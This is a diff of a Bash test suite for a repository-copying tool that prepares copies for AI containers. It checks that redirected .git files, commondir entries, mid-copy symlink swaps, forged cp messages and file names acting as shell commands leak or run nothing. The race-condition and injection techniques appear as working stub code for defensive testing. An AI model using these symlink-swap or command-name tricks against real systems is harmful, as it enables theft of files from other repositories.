 g "$O" config core.worktree "$O"
 make
 stands "separate: its git directory lies elsewhere, and names this folder"
@@ -1297,7 +2117,7 @@ for f in .git .git/worktrees/tree; do
   world "theirs${f//\//_}"; commit_in "$O" secret.txt LEAK; g "$O" push -q origin main; g "$O" config user.name LEAK; g "$O" worktree add -q "$TMP/orig/tree" -b wt-x; other="$O"; WATCH=("$other")
   O="$TMP/orig/shared${f//\//_}"; mkdir "$O"; printf 'gitdir: %s/%s\n' "$other" "$f" > "$O/.git"
   make
-  refused "theirs: a .git file that names another repository's $f" 1 "" " container can have written that"
+  refused "theirs: a .git file that names another repository's $f" 5 "" " container can have written that"
   g "$other" worktree remove --force "$TMP/orig/tree"; g "$other" branch -D wt-x
 done
 
@@ -1307,19 +2127,19 @@ done
 world others; commit_in "$O" secret.txt LEAK; g "$O" push -q origin main; g "$O" config user.name LEAK; other="$O"
 world common_file; WATCH=("$other"); rm -rf "${O:?}/.git"; mkdir "$O/g"; printf 'gitdir: g\n' > "$O/.git"; cp "$other/.git/HEAD" "$O/g/HEAD"; printf '%s/.git\n' "$other" > "$O/g/commondir"
 make
-refused "common: a .git file, and in the original a directory whose commondir names another repository" 1 "" "another repository"
+refused "common: a .git file, and in the original a directory whose commondir names another repository" 5 "" "another repository"
 printf '%s/.git\n' "$O" > "$O/g/gitdir"
 make
-refused "common: the same with a gitdir that names this folder" 1 "" "another repository"
+refused "common: the same with a gitdir that names this folder" 5 "" "another repository"
 world common_main; g "$O" worktree add -q "$TMP/orig/common_wt" -b wt-x; WATCH=("$O" "$other"); main="$O"; O="$TMP/orig/common_wt"
 make
 stands "common: a linked worktree, as it is"
 printf '%s/.git\n' "$other" > "$main/.git/worktrees/common_wt/commondir"
 make
-refused "common: a linked worktree's directory whose commondir names another repository" 1 "" "another repository"
+refused "common: a linked worktree's directory whose commondir names another repository" 5 "" "another repository"
 g "$other" worktree add -q "$TMP/orig/others_wt" -b wt-y; mkdir "$TMP/orig/taken"; O="$TMP/orig/taken"; printf 'gitdir: %s/.git/worktrees/others_wt\n' "$other" > "$O/.git"
 make
-refused "common: a .git file that names another folder's worktree" 1 "" "another repository"
+refused "common: a .git file that names another folder's worktree" 5 "" "another repository"
 world common_super; g "$O" submodule add -q "$TMP/remote/lib0.git" lib; WATCH=("$O" "$other"); super="$O"; O="$O/lib"; g "$O" checkout -q main
 make
 stands "common: a submodule's checkout, as it is"
@@ -1328,48 +2148,42 @@ make
 stands "common: the same with a sparse checkout, for which git has moved the setting that names it"
 printf '%s/.git\n' "$other" > "$super/.git/modules/lib/commondir"
 make
-refused "common: a submodule's directory whose commondir names another repository" 1 "" "another repository"
+refused "common: a submodule's directory whose commondir names another repository" 5 "" "another repository"
 
-# The same for a moment only: .git is a file, or its commondir names another repository, while
-# git is asked where things are, and what it was before and after.
-for f in file commondir; do for i in --absolute-git-dir --git-common-dir; do
-  world "swapped_$f$i"; WATCH=("$other")
-  if [[ "$f" == file ]]; then swap="mv '$O/.git' '$O/.git.was'; echo 'gitdir: $other/.git' > '$O/.git'" back="rm -f '$O/.git'; mv '$O/.git.was' '$O/.git'"
-  else swap="echo '$other/.git' > '$O/.git/commondir'" back="mv '$O/.git' '$O/.git.was'; : > '$O/.git'; (sleep 0.3; rm -f '$O/.git'; rm -f '$O/.git.was/commondir'; mv '$O/.git.was' '$O/.git') >/dev/null 2>&1 &"; fi
-  printf '#!/usr/bin/env bash\ncase "$*" in *%s*) %s; "%s" "$@"; rc=$?; : > "%s"; %s\nexit $rc ;; esac\nexec "%s" "$@"\n' "$i" "$swap" "$(command -v git)" "$TMP/swapped" "$back" "$(command -v git)" > "$TMP/stubgit/git"
-  rm -f "${TMP:?}/swapped"; WAS="$PATH" CHANGED_WAS=$CHANGED FAILS_WAS=$fails; PATH="$TMP/stubgit:$PATH"; make >/dev/null; PATH="$WAS" CHANGED=$CHANGED_WAS fails=$FAILS_WAS      # the stub changed it
-  [[ -e "$TMP/swapped" ]] || fail "swapped: the premise, git was asked for $i"
-  is "swapped: .git's $f, while git is asked for $i, brings nothing of another repository" "" "$(leaks | head -n 3 | tr '\n' ' ')"
-done; done
-
-# By an absolute path, by a relative one, and by another link.
-world linked_parts; mkdir "$O/.git/parts" "$O/.git/git-crypt"; printf 'key\n' > "$O/.git/parts/key"; ln -s ../parts/key "$O/.git/git-crypt/one"; ln -s one "$O/.git/git-crypt/two"
-printf '#!/bin/sh\n' > "$O/.git/hooks/pre-commit"
-for f in objects hooks info; do mv "$O/.git/$f" "$O/.git/parts/$f"; ln -s "$O/.git/parts/$f" "$O/.git/$f"; done
-for f in "$O"/.git/parts/objects/[0-9a-f][0-9a-f]; do mv "$f" "$O/.git/parts/${f##*/}"; ln -s "../${f##*/}" "$f"; done
-make
-stands "linked_parts: links that stay in the git directory"
-is "linked_parts: all of it is there, and nothing is said" "key key #!/bin/sh " "$(cat "$C/.git/git-crypt/one" "$C/.git/git-crypt/two" "$C/.git/hooks/pre-commit" 2>&1 | tr '\n' ' ')$(said)"
-is "linked_parts: as files" "" "$(find "$C/.git" -type l)"
-
-world lender; commit_in "$O" b.txt; g "$O" push -q origin main; commit_in "$O" private.txt; private="$(git -C "$O" rev-parse HEAD)"
-git clone -q --shared "$O" "$TMP/orig/borrower" 2>/dev/null; WATCH=("$O"); O="$TMP/orig/borrower"; g "$O" remote set-url origin "$R"; g "$O" fetch -q; g "$O" remote set-head origin main; g "$O" tag -am ann v1 origin/main
-[[ -s "$O/.git/objects/info/alternates" ]] || fail "borrowed: the premise, objects taken from another repository"
-make
-stands "borrowed: an original that takes objects from another repository"
-[[ "$(said)" == NOTE:*"$TMP/orig/lender/.git/objects"* ]] && pass "borrowed: which is said, by its name" || fail "borrowed: which is said, by its name: $(said)"
-is "borrowed: and all of its history is there" "" "$(c fsck --full --no-dangling --no-progress)"
-git -C "$C" cat-file -e "$private" 2>/dev/null && fail "borrowed: a commit of that repository's own came along" || pass "borrowed: nothing else of that repository came along"
+# The same for a moment only, again and again: the original's own path, its .git, or the
+# commondir in that leads to another repository for some milliseconds. A launch says which folder
+# it has looked at. There is a copy of that one then, or none.
+world whose; commit_in "$O" mine.txt; g "$O" push -q origin main; id="$(number "$O")"; made=0
+for f in "" /.git /.git/commondir; do
+  if [[ "$f" == */commondir ]]; then there="printf '%s\n' '$other/.git' > '$O$f'" back="rm -f '$O$f'"
+  else there="mv '$O$f' '$O.was' && ln -s '$other$f' '$O$f'" back="rm -f '$O$f' && mv '$O.was' '$O$f'"; fi
+  for (( i = 0; i < 12; i++ )); do
+    rm -f "${TMP:?}/enough"; bash -c "while [[ ! -e '$TMP/enough' ]]; do $there; sleep 0.0$(( i % 4 + 1 )); $back; sleep 0.0$(( i * 7 % 9 + 1 )); done" & turner=$!
+    C="$TMP/copies/whose.$(( ++RUNS ))" S="$TMP/copies/whose.$RUNS.side"; p_timeout 60 "$SCRIPT" --original-id="$id" --for-container="$S" "$O" "$C" >"$TMP/out" 2>"$TMP/err"; RC=$?
+    : > "$TMP/enough"; wait "$turner"
+    [[ -z "$(leaks)" ]] || fail "whose: ${f:-the original itself} leads elsewhere now and then: something of that is in the copy: $(leaks | head -n 3 | tr '\n' ' ')"
+    [[ "$RC" != 0 ]] || { made=$(( made + 1 )); [[ "$(cat "$C/mine.txt")" == mine.txt ]] || fail "whose: ${f:-the original itself}: a copy without its files"; }
+    [[ "$RC" == 0 || ( ! -e "$C" && ! -e "$S" ) ]] || fail "whose: ${f:-the original itself}: half a copy is left"
+  done
+  pass "whose: ${f:-the original itself} leads elsewhere now and then, 12 times, and nothing of that comes"
+done
+(( made > 0 )) && pass "whose: there were copies all the same" || fail "whose: there was no copy at all: $(said)"
 
 world partial_from; mkdir "$O/d"; for f in 1 2 3; do commit_in "$O" "d/$f" "$f"; done; commit_in "$O" a.txt later; g "$O" push -q origin main; git -C "$R" config uploadpack.allowFilter true
 O="$TMP/orig/partial"; clone "file://$R" "$O" --filter=blob:none
 make
 stands "partial_clone"
-is "partial_clone: it is one too" "true blob:none" "$(c config remote.origin.promisor) $(c config remote.origin.partialCloneFilter)"
-is "partial_clone: and gets what it does not have" "a.txt" "$(c show HEAD~4:a.txt)"
+is "partial_clone: it is one too, for a container" "true blob:none" "$(s remote.origin.promisor) $(s remote.origin.partialCloneFilter)"
+# git asks a promisor by itself, wherever it lacks an object: an editor's history would start ssh
+# to an address that a container can have written.
+printf '#!/bin/sh\necho ssh >> "%s"\nexit 1\n' "$TMP/ran" > "$TMP/bin/ssh-asks"; chmod +x "$TMP/bin/ssh-asks"; rm -f "${TMP:?}/ran"; git config --file "$C/.git/config" remote.origin.url ssh://git@example.invalid/x.git
+for f in 'log -1 --stat' 'log -p' 'blame a.txt' 'show HEAD~4:a.txt' status 'diff HEAD~3' 'fsck' 'gc'; do GIT_CONFIG_GLOBAL=/dev/null GIT_SSH_COMMAND="$TMP/bin/ssh-asks" git -C "$C" $f; done >/dev/null 2>&1
+unspied "partial_clone: on the host git asks nobody for what is missing"
+[[ "$(said)" == "WARNING: a partial clone: git on the host cannot show older versions here; the container can"*" " && "$(wc -l < "$TMP/err")" -eq 1 ]] && pass "partial_clone: which is said" || fail "partial_clone: which is said: $(said)"
+mounted; is "partial_clone: a container gets what it does not have" "a.txt" "$(c show HEAD~4:a.txt)"
 commit_in "$TMP/orig/partial_from" a.txt newest; g "$TMP/orig/partial_from" push -q origin main; g "$O" fetch -q
 make
-refused "partial_clone: files of the default branch that only the remote has" 1 "" "git diff --stat HEAD origin/main"
+refused "partial_clone: files of the default branch that only the remote has" 5 "" " HEAD origin/main"
 git -C "$O" diff --stat HEAD origin/main >/dev/null 2>&1
 make
 stands "partial_clone: the command it names brings them"
@@ -1378,7 +2192,7 @@ world shallow_from; commit_in "$O" b.txt; commit_in "$O" c.txt; g "$O" push -q o
 make
 stands "shallow"
 is "shallow: as deep as the original" "true 1" "$(c rev-parse --is-shallow-repository) $(c rev-list --count HEAD)"
-g "$C" fetch -q --unshallow; is "shallow: and can be made whole" "$(git -C "$R" rev-list --count main)" "$(c rev-list --count HEAD)"
+mounted; g "$C" fetch -q --unshallow; is "shallow: and can be made whole" "$(git -C "$R" rev-list --count main)" "$(c rev-list --count HEAD)"
 
 # Branches whose names differ in their letters alone. A clone has them in one file;
 # as files of their own, macOS could not hold them.
@@ -1396,17 +2210,17 @@ for format in ref-format=reftable object-format=sha256; do
     stands "formats: an original in $name"
     is "formats: its history is there" "$(git -C "$O" rev-parse origin/main v1)" "$(c rev-parse HEAD v1)"
     is "formats: a copy's refs are files, which every git reads" "" "$(c config --local extensions.refStorage)"
-  else pass "formats: skipped, this git does not know $name"; fi
+  else skip "formats: this git does not know $name"; fi
 done
 
 # Whatever the caller's shell and git are set to.
 world surroundings; git config --file "$TMP/gitconfig" init.defaultRefFormat reftable; git config --file "$TMP/gitconfig" init.templateDir "$TMP/template"; git config --file "$TMP/gitconfig" submodule.recurse true
 git config --file "$TMP/gitconfig" user.useConfigOnly true; mkdir -p "$TMP/template/hooks"; printf 'x\n' > "$TMP/template/planted"
 ( export GIT_DIR="$TMP/world/.git" GIT_WORK_TREE="$TMP/world" GIT_INDEX_FILE="$TMP/no.index" GIT_OBJECT_DIRECTORY="$TMP/no.objects" CDPATH="$TMP" GIT_DEFAULT_HASH=sha256 GIT_DEFAULT_REF_FORMAT=reftable GIT_TEMPLATE_DIR="$TMP/template"
-  unset GIT_AUTHOR_NAME GIT_AUTHOR_EMAIL GIT_COMMITTER_NAME GIT_COMMITTER_EMAIL; make; printf '%s\n%s\n' "$RC" "$C" > "$TMP/surroundings" ); { read -r RC; read -r C; } < "$TMP/surroundings"; OUT=""
+  unset GIT_AUTHOR_NAME GIT_AUTHOR_EMAIL GIT_COMMITTER_NAME GIT_COMMITTER_EMAIL; make; printf '%s\n' "$RC" "$C" "$S" > "$TMP/surroundings" ); { read -r RC; read -r C; read -r S; } < "$TMP/surroundings"; OUT=""
 for k in init.defaultRefFormat init.templateDir submodule.recurse user.useConfigOnly; do git config --file "$TMP/gitconfig" --unset "$k"; done
 stands "surroundings: variables and settings that point git elsewhere"
-is "surroundings: it is a copy of the folder named" "$R" "$(c remote get-url origin)"
+is "surroundings: it is a copy of the folder named" "$R" "$(s remote.origin.url)"
 no_file "surroundings: nothing of a template" .git/planted
 no_file "surroundings: no reftable" .git/reftable
 
@@ -1417,7 +2231,7 @@ mkdir -p "$O/ignored/a b" "$O/vendor/[y]*"; printf 'x\n' > "$O/ignored/a b/ü'"$
 make
 stands "odd_names: a space, an apostrophe, ü, [, * in the path, the branch and the files" "HEAD|.|dév/ü'x"
 is "odd_names: ignored files with odd names" "xxx" "$(cat "$C/ignored/a b/ü'"$'\n''1' "$C/vendor/[y]*/-r" "$C/-f.env" | tr -d '\n')"
-is "odd_names: a link into such an original" "../a.txt" "$(readlink "$C/ignored/abs")"
+no_file "odd_names: a link into such an original" ignored/abs
 no_file "odd_names: a repository under such a name" 'vendor/[y]*/z'
 
 # Names that are commands, wherever a repository has names: none of them is run.
@@ -1428,7 +2242,7 @@ mkdir -p "$O/node_modules/$sub/$run" "$O/a$run/node_modules" "$O/.git/git-crypt/
 ln -s "$O/$run" "$O/node_modules/$sub/$run/link"; git init -q "$O/vendor/$sub"; printf 'x\n' > "$O/vendor/$run"; printf '#!/bin/sh\n' > "$O/.git/hooks/$run"
 g "$O" config "filter.$run.clean" cat; g "$O" config "filter.$run.smudge" cat; g "$O" config include.path ../mine.conf; git config --file "$O/mine.conf" "filter.$sub.smudge" cat; g "$O" config "x.$sub.y" z; g "$O" config "remote.$sub.url" git@example.invalid:x.git; g "$O" config "branch.$run.merge" x
 cd "$TMP/here" || exit 1; make; cd "$TMP" || exit 1
-stands "names: that are commands" 'HEAD|.|main' "HEAD|mod$sub|-"
+stands "names: that are commands" 'HEAD|.|main'
 is "names: all of it is there" "xxxxx" "$(cat "$C/node_modules/$sub/$run/$sub" "$C/a$run/node_modules/$run" "$C/a$run/$sub.env" "$C/$run.env" "$C/vendor/$run" 2>&1 | tr -d '\n')"
 is "names: which did not run" "" "$(find "$TMP" "$C" -name ran_name)"
 
@@ -1461,6 +2275,13 @@ C="$TMP/copies/of_nothing"
 ( cd "$TMP/copies" && "$SCRIPT" "$O" "" ) >"$TMP/out" 2>"$TMP/err"; is "dest: one without a name is refused, and that is said" "1 ERROR: empty" "$? $(cut -c1-6 "$TMP/err") $(grep -o empty "$TMP/err")"
 "$SCRIPT" --help >"$TMP/out" 2>"$TMP/err"; is "--help" "0 Usage" "$? $(cut -c1-5 "$TMP/out" | head -n 1)"
 "$SCRIPT" "$O" >"$TMP/out" 2>"$TMP/err"; is "dest: none is given" "1 Usage" "$? $(cut -c1-5 "$TMP/err" | head -n 1)"
+world main_of_worktree; f="$O"; O="$TMP/orig/linked_here"; g "$f" worktree add -q "$O" -b linked
+for C in "$f/.git/copy" "$f/.git/worktrees/copy"; do
+  "$SCRIPT" "$O" "$C" >"$TMP/out" 2>"$TMP/err"; is "dest: one inside the git directory of a worktree's repository is refused: ${C#"$f/"}" "1 ERROR: the copy would lie inside the original gone" "$? $(sed 's/: [^:]*$//' "$TMP/err") $([[ -e "$C" ]] || echo gone)"
+done
+world works_elsewhere; mkdir "$TMP/orig/its_files"; g "$O" config core.worktree "$TMP/orig/its_files"
+make
+refused "not_top: core.worktree names another folder" 3 not-top ""
 
 # ── Something goes wrong half way ────────────────────────────────────────────
 
@@ -1469,11 +2290,16 @@ REAL="$(command -v cp)"
 stub() { printf '#!/usr/bin/env bash\nREAL=%q TMP=%q O=%q\n%s\n' "$REAL" "$TMP" "$O" "$1" > "$TMP/stub/cp"; chmod +x "$TMP/stub/cp"; }
 with_stub() { local PATH="$TMP/stub:$PATH"; make; }
 mkdir "$TMP/stub"
+# full, not_full: from here on the df that is found there says that the disk is full, or none is.
+full() { printf '#!/bin/sh\nprintf "Filesystem 1024-blocks Used Available Capacity Mounted on\\n/dev/x y 100 100 0 100%%%% /a b\\n"\n' > "$TMP/stub/df"; chmod +x "$TMP/stub/df"; }
+not_full() { rm -f "${TMP:?}/stub/df"; }
 # The stat that the script takes: see STAT there.
 STAT="$(command -v gnustat || command -v stat)"
 
 world no_space; g "$O" config remote.origin.url https://user:hunter2@example.invalid/x.git; stub 'echo "cp: x: No space left on device" >&2; exit 1'
 with_stub
+refused "no_space: only a message says so, and that is no proof" 5 "" "No space left on device"
+full; with_stub
 refused "no_space" 1 "" "No space left on device"
 [[ "$(said)" != *hunter2* ]] && pass "no_space: no word of the password in the URL" || fail "no_space: $(said)"
 # Later on, with a folder in the half copy that nobody may write to.
@@ -1481,13 +2307,32 @@ printf 'x\n' > "$O/1.env"; mkdir -p "$O/ignored/ro"; printf 'x\n' > "$O/ignored/
 stub '"$REAL" "$@" || exit; case "$*" in *ignored*) echo "cp: x: No space left on device" >&2; exit 1 ;; esac'
 with_stub
 refused "no_space: while the ignored files are copied" 1 "" "No space left on device"
-chmod 755 "$O/ignored/ro"
+chmod 755 "$O/ignored/ro"; not_full
+# cp itself is told how large a file may be, so that none without an end fills the disk first.
+world limited; g "$O" gc -q; stub 'ulimit -S -f >> "$TMP/limits"; exec "$REAL" "$@"'; printf 'x\n' > "$O/1.env"; with_stub
+is "limited: each cp knows how much it may write" "0 1024 262144 4096 unlimited" "$RC $(LC_ALL=C sort -u "$TMP/limits" | tr '\n' ' ' | sed 's/ $//')"
+# What is removed is what was made, wherever its path leads by then.
+world undone; printf 'x\n' > "$O/1.env"; mkdir "$TMP/copies/keep"; printf 'mine\n' > "$TMP/copies/keep/f"
+stub "[[ \"\$*\" != *1.env* ]] || { mv '$TMP/copies/$(( RUNS + 1 ))/undone' '$TMP/copies/was'; ln -s '$TMP/copies/keep' '$TMP/copies/$(( RUNS + 1 ))/undone'; exit 1; }; exec \"\$REAL\" \"\$@\""
+with_stub
+is "undone: a copy that fails, and its path is a link by then" "5 mine  1" "$RC $(cat "$TMP/copies/keep/f") $(ls -A "$TMP/copies/was") $(grep -c 'half a copy is left' "$TMP/err")"
+stub 'exec "$REAL" "$@"'
+# macOS's cp prints a name as it is. So one can have a message of cp's in it.
+if [[ "$(id -u)" != 0 ]]; then
+  world forged; stub 'exec "$REAL" "$@"'; mkdir "$O/ignored"; printf 'x\n' > "$O/ignored/good"
+  for f in 'No space left on device' 'No such file or directory' 'Bad moon rising'; do printf 'x\n' > "$O/ignored/x: $f"$'\n'"cp: y"; done; chmod 000 "$O/ignored/x"*
+  make
+  is "forged: names with a message of cp's in them are files that cannot be read" "0 good 1" "$RC $(ls -A "$C/ignored" 2>/dev/null) $(grep -c '^WARNING: ignored files that could not be read, or whose path is too long in the copy, are not there' "$TMP/err")"
+  chmod 644 "$O/ignored/x"*
+  make
+  is "forged: and come where they can be" "0 4" "$RC $(find "$C/ignored" -type f -print0 | tr -dc '\000' | wc -c | tr -d ' ')"
+else skip "forged: root may read everything"; fi
 
 if command -v chflags >/dev/null 2>&1; then
-  world locked_half; mkdir "$O/ignored"; printf 'x\n' > "$O/ignored/1"; chflags uchg "$O/ignored/1"
+  full; world locked_half; mkdir "$O/ignored"; printf 'x\n' > "$O/ignored/1"; chflags uchg "$O/ignored/1"
   stub '"$REAL" "$@" || exit; case "$*" in *ignored*) echo "cp: x: No space left on device" >&2; exit 1 ;; esac'
   with_stub
-  refused "locked: half a copy with a locked file in it" 1 "" "No space left on device"
+  refused "locked: half a copy with a locked file in it" 1 "" "No space left on device"; not_full
   # A link that is locked, in a folder that changes once: it goes, and comes again.
   world locked_link; mkdir "$O/ignored"; ln -s 2 "$O/ignored/l"; chflags -h uchg "$O/ignored/l"
   stub '"$REAL" "$@" || exit; [[ "$*" != *./l\ * || -e "$TMP/locked_link" ]] || { : > "$TMP/locked_link"; : > "$O/ignored/tmp_a"; rm -f "$O/ignored/tmp_a"; }'
@@ -1516,9 +2361,9 @@ case "$* " in *"./2 "*) if [[ ! -e "$TMP/was_denied" ]]; then : > "$TMP/was_deni
 exec "$REAL" "$@"'
   CHANGED_WAS=$CHANGED FAILS_WAS=$fails; with_stub >/dev/null; CHANGED=$CHANGED_WAS fails=$FAILS_WAS      # the stub changed it
   [[ -e "$TMP/was_denied" ]] || fail "denied: the premise, a name was exchanged"
-  is "denied: one that came through a link goes again" "0 mine " "$RC $(cat "$C/ignored/lib/2") $(leaks)$(said)"
+  is "denied: one that came through a link goes again" "0 mine NOTE: ignored links into the original are not in the copy, nor to a folder above it: ignored/lib/x " "$RC $(cat "$C/ignored/lib/2") $(leaks)$(said)"
   /bin/chmod -N "$TMP/denied" "${denied[@]}"
-else pass "denied: skipped, no such lists here"; fi
+else skip "denied: no such lists here"; fi
 
 # What came of a folder that changed, and cannot be removed, may be anything.
 world not_undone; mkdir "$O/ignored"; printf 'x\n' > "$O/ignored/2"; printf 'x\n' > "$O/ignored/3"; stub 'exec "$REAL" "$@"'
@@ -1526,7 +2371,7 @@ sed "s,^REAL=[^ ]*,REAL=$(command -v rm)," "$TMP/stub/cp" | sed 's,^exec .*,case
 stub 'case "${!#}" in */ignored/) : > "$O/ignored/tmp_a"; rm -f "$O/ignored/tmp_a" ;; esac; exec "$REAL" "$@"'
 CHANGED_WAS=$CHANGED FAILS_WAS=$fails; with_stub >/dev/null; CHANGED=$CHANGED_WAS fails=$FAILS_WAS      # the stub changed it
 rm -f "${TMP:?}/stub/rm"
-refused "not_undone: a file that came while its folder changed, and cannot be removed" 1 "" "cannot be taken away"
+refused "not_undone: a file that came while its folder changed, and cannot be removed" 5 "" "cannot be taken away"
 
 # git packs the original's objects between cp's look at the packs and at the
 # single files, so that cp finds them in neither place.
@@ -1548,17 +2393,17 @@ stands "vanished: an ignored file that went meanwhile"
 world cp_says; printf 'x\n' > "$O/1.env"
 says() { stub '"$REAL" "$@" || exit; case "$*" in *1.env*) '"$1"' ;; esac'; with_stub; }
 says 'echo "cp: ./1.env: Bad moon rising" >&2; echo "cp: ./2.env: No such file or directory" >&2; exit 1'
-refused "cp_says: a trouble before a file that went" 1 "" "Bad moon rising"
+refused "cp_says: a trouble before a file that went" 5 "" "Bad moon rising"
 says 'echo "cp: ./1.env: Bad moon rising" >&2; echo "cp: ./2.env: Permission denied" >&2; exit 1'
-refused "cp_says: a trouble before a file that may not be read" 1 "" "Bad moon rising"
+refused "cp_says: a trouble before a file that may not be read" 5 "" "Bad moon rising"
 says 'echo "cp: ./2.env: Permission denied" >&2; echo "cp: ./1.env: Bad moon rising" >&2; exit 1'
-refused "cp_says: a trouble after one" 1 "" "Bad moon rising"
+refused "cp_says: a trouble after one" 5 "" "Bad moon rising"
 says 'exit 1'
-refused "cp_says: nothing, and a status" 1 "" "ignored files"
+refused "cp_says: nothing, and a status" 5 "" "ignored files"
 says 'kill -KILL $$'
-refused "cp_says: nothing, since it was ended" 1 "" "ignored files"
+refused "cp_says: nothing, since it was ended" 5 "" "ignored files"
 says 'echo "cp: ./2.env: No such file or directory" >&2; kill -KILL $$'
-refused "cp_says: something harmless, and then it was ended" 1 "" "ignored files"
+refused "cp_says: something harmless, and then it was ended" 5 "" "ignored files"
 says 'echo "cp: ./1.env: No such file or directory" >&2; exit 1'
 stands "cp_says: that a file went, each time"
 [[ ! -e "$C/1.env" && "$(said)" == "WARNING: "*"kept changing"* ]] && pass "cp_says: then it is left out, and said" || fail "cp_says: then it is left out, and said: $(said), $(ls "$C/1.env" 2>&1)"
@@ -1587,19 +2432,18 @@ rm -f "${TMP:?}"/stub/{stat,gnustat}; [[ -e "$TMP/seconds" ]] || fail "whole_sec
 is "whole_seconds: nothing of what the link led to is in the copy" "0 mine " "$RC $(cat "$C/ignored/2") $(leaks)$(said)"
 
 # An agent in another container turns a folder while cp is about to read in it.
-world turned; mkdir -p "$O"/.git/{git-crypt,parts,lfs} "$O/pkg" "$O/late" "$OUTSIDE/turned"; printf 'key\n' > "$O/.git/git-crypt/key"
-printf 'held\n' > "$O/.git/parts/held"; ln -s ../parts "$O/.git/lfs/objects"; ln -s ../../parts/held "$O/.git/info/held"
+world turned; mkdir -p "$O/.git/git-crypt/keys" "$O/pkg" "$O/late" "$OUTSIDE/turned"; printf 'key\n' > "$O/.git/git-crypt/keys/key"
 commit_in "$O" pkg/tracked; commit_in "$O" late/tracked; g "$O" push -q origin main; for f in pkg/1.env late/2.env; do printf 'mine\n' > "$O/$f"; done
-for f in key held 1.env 2.env; do printf 'LEAK\n' > "$OUTSIDE/turned/$f"; done; ln -sf ../parts/held "$O/.git/info/held"
+for f in key 1.env 2.env; do printf 'LEAK\n' > "$OUTSIDE/turned/$f"; done
 turn='turn() { [[ -e "$1.was" ]] || { mv "$1" "$1.was"; ln -s "$TMP/outside/turned" "$1"; }; }'
 stub "$turn"'
-case "$*" in *git-crypt*) turn "$O/.git/git-crypt" ;; */held\ *) turn "$O/.git/parts" ;; *1.env*) turn "$O/pkg" ;; esac; exec "$REAL" "$@"'
-sed "s,^REAL=[^ ]*,REAL=$(command -v mkdir)," "$TMP/stub/cp" | sed 's,^case .*,case "$*" in */late*) turn "$O/late" ;; esac; exec "$REAL" "$@",' > "$TMP/stub/mkdir"; chmod +x "$TMP/stub/mkdir"
+case "$*" in *git-crypt*) turn "$O/.git/git-crypt/keys" ;; *1.env*) turn "$O/pkg" ;; esac; exec "$REAL" "$@"'
+sed "s,^REAL=[^ ]*,REAL=$(command -v mkdir)," "$TMP/stub/cp" | sed 's,^case .*,case "$*" in */.ai-containers*) turn "$O/late" ;; esac; exec "$REAL" "$@",' > "$TMP/stub/mkdir"; chmod +x "$TMP/stub/mkdir"
 CHANGED_WAS=$CHANGED FAILS_WAS=$fails; with_stub >/dev/null; CHANGED=$CHANGED_WAS fails=$FAILS_WAS      # the stubs changed it
 rm -f "${TMP:?}/stub/mkdir"
-for f in .git/git-crypt .git/parts pkg late; do [[ -L "$O/$f" ]] || fail "turned: the premise, $f was turned"; done
-swept "turned: folders that become links while they are copied" 'git-crypt' 'late' 'pkg' 'info/held'
-for f in pkg/1.env late/2.env .git/info/held .git/git-crypt/key; do no_file "turned: nothing is taken from there" "$f"; done
+for f in .git/git-crypt/keys pkg late; do [[ -L "$O/$f" ]] || fail "turned: the premise, $f was turned"; done
+swept "turned: folders that become links while they are copied" 'git-crypt' 'late' 'pkg'
+for f in pkg/1.env late/2.env .git/git-crypt/keys/key; do no_file "turned: nothing is taken from there" "$f"; done
 
 # The whole .git, exchanged for a link once the script has found it: what that leads to lies
 # elsewhere, whatever its name says.
@@ -1607,7 +2451,7 @@ world git_turned; git clone -q "$R" "$OUTSIDE/turned.d" 2>/dev/null; cp -Rp "$OU
 stub '[[ -e "$O/.git.was" ]] || { mv "$O/.git" "$O/.git.was"; ln -s "$TMP/outside/turned.git" "$O/.git"; }; exec "$REAL" "$@"'
 CHANGED_WAS=$CHANGED FAILS_WAS=$fails; with_stub >/dev/null; CHANGED=$CHANGED_WAS fails=$FAILS_WAS      # the stub changed it
 [[ -L "$O/.git" ]] || fail "git_turned: the premise, it was turned"
-refused "git_turned: .git becomes a link that leads out" 1 "" "leads out of the original"
+refused "git_turned: .git becomes a link that leads out" 5 "" "leads out of the original"
 is "git_turned: nothing of it is in a copy" "" "$(leaks)"
 
 # What was looked at has to be what is copied from: the folder, or the directory that has the
@@ -1622,10 +2466,10 @@ turns() {  # <path> <what a link in its place leads to>
 }
 other="$TMP/orig/others"; world turns_main; g "$O" worktree add -q "$TMP/orig/turns_wt" -b wt-x; main="$O"; O="$TMP/orig/turns_wt"
 turns "$main/.git" "$other/.git"
-is "turns: a linked worktree's main repository, after it was found: nothing of another is copied" "1 " "$RC $(leaks | head -n 3 | tr '\n' ' ')"
+is "turns: a linked worktree's main repository, after it was found: nothing of another is copied" "no " "$([[ "$RC" == 0 ]] || echo no) $(leaks | head -n 3 | tr '\n' ' ')"
 world turns_original; printf 'x\n' > "$O/1.env"
 turns "$O" "$other"
-is "turns: the original itself: nothing of another is copied" "1 " "$RC $(leaks | head -n 3 | tr '\n' ' ')"
+is "turns: the original itself: it is the one that was there at first, and nothing of another is copied" "0 x " "$RC $(cat "$C/1.env" 2>&1) $(leaks | head -n 3 | tr '\n' ' ')"
 rm -f "${TMP:?}/stubgit/git"
 
 # What hold() names is the folder that it has opened, also where its path leads elsewhere by
@@ -1639,10 +2483,20 @@ if [[ "$(uname -s)" == Darwin ]]; then what='/.vol/*'; else what='/dev/fd/*'; fi
 # shellcheck disable=SC2053  # a pattern
 [[ "$named" == $what ]] && pass "held: by a name of its own, whatever comes to its path" || fail "held: by a name of its own, whatever comes to its path: $named"
 
+# Linux gives two changes within a tick the same time. So whoever has asked a folder waits for
+# the next one, or a name that another has taken in between would count as the one that was there.
+if [[ "$OSTYPE" != darwin* ]]; then
+  world pauses; printf 'x\n' > "$O/1.env"; rm -f "${TMP:?}/order"
+  for f in sleep cp; do printf '#!/bin/sh\nprintf "%%s\\t%%s\\t%%s\\n" %s "$PPID" "$*" >> "%s/order"\nexec "%s" "$@"\n' "$f" "$TMP" "$(command -v "$f")" > "$TMP/stub/$f"; chmod +x "$TMP/stub/$f"; done
+  with_stub; rm -f "${TMP:?}/stub/sleep"; stub 'exec "$REAL" "$@"'
+  is "pauses: before the files of each folder are copied" "0 yes " "$RC $(awk -F '\t' '$1 == "sleep" && $3 >= 0.01 { slept[$2] = 1 } $1 == "cp" && $3 !~ /for container/ { n++; if (!($2 in slept)) print $3 } END { if (n > 3) print "yes" }' "$TMP/order" | tr '\n' ' ')"
+else skip "pauses: macOS gives each change a time of its own"; fi
+
 # One further up, turned after the folder in it was entered for the first time: that one
 # does not change at all, but the second way to it leads elsewhere.
